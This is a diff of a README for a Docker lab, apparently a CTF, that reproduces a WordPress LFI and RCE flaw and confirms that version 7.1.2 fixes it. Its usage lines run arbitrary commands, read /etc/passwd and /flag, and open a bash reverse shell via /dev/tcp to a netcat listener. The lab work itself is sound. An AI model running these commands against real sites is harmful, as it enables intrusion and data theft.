@@ -112,16 +112,16 @@ docker compose up -d
 #    http://localhost:8082/wp-admin/install.php
 
 # 3. Run the exploit — RCE on vulnerable version
-python3 script_github.py --url http://localhost:8081 --mode rce --cmd "whoami"
-python3 script_github.py --url http://localhost:8081 --mode rce --cmd "id"
-python3 script_github.py --url http://localhost:8081 --mode rce --cmd "cat /flag"
+python3 exploit_CVE.py --url http://localhost:8081 --mode rce --cmd "whoami"
+python3 exploit_CVE.py --url http://localhost:8081 --mode rce --cmd "id"
+python3 exploit_CVE.py --url http://localhost:8081 --mode rce --cmd "cat /flag"
 
 # 4. Read arbitrary files — LFI
-python3 script_github.py --url http://localhost:8081 --mode read --read /flag
-python3 script_github.py --url http://localhost:8081 --mode read --read /etc/passwd
+python3 exploit_CVE.py --url http://localhost:8081 --mode read --read /flag
+python3 exploit_CVE.py --url http://localhost:8081 --mode read --read /etc/passwd
 
 # 5. Prove the fix — same exploit fails on 7.1.2
-python3 script_github.py --url http://localhost:8082 --mode rce --cmd "whoami"
+python3 exploit_CVE.py --url http://localhost:8082 --mode rce --cmd "whoami"
 ```
 
 ## Reverse Shell
@@ -144,7 +144,7 @@ nc -lvnp 4444
 **Step 3: Send the reverse shell** (use the gateway IP, not `127.0.0.1`):
 
 ```bash
-python3 script_github.py --url http://localhost:8081 --mode rce \
+python3 exploit_CVE.py --url http://localhost:8081 --mode rce \
   --cmd "bash -c 'bash -i >& /dev/tcp/172.19.0.1/4444 0>&1 &'" --depth 7
 ```
 
@@ -163,7 +163,7 @@ cat /flag     # M2CYSEC{lfi_via_page_template_traversal}
 ## Script Usage
 
 ```
-python3 script_github.py [OPTIONS]
+python3 exploit_CVE.py [OPTIONS]
 
 Options:
   --url URL          WordPress base URL (default: http://127.0.0.1:8081)
@@ -178,7 +178,8 @@ Options:
 
 ```
 ├── compose.yaml        # Docker lab (vulnerable 8081 + fixed 8082)
-├── script_github.py    # Exploit PoC (LFI + RCE)
+├── exploit_CVE.py      # Exploit PoC (LFI + RCE)
+├── script_github.py    # Original read-mode script (reference)
 └── README.md           # This file
 ```
 
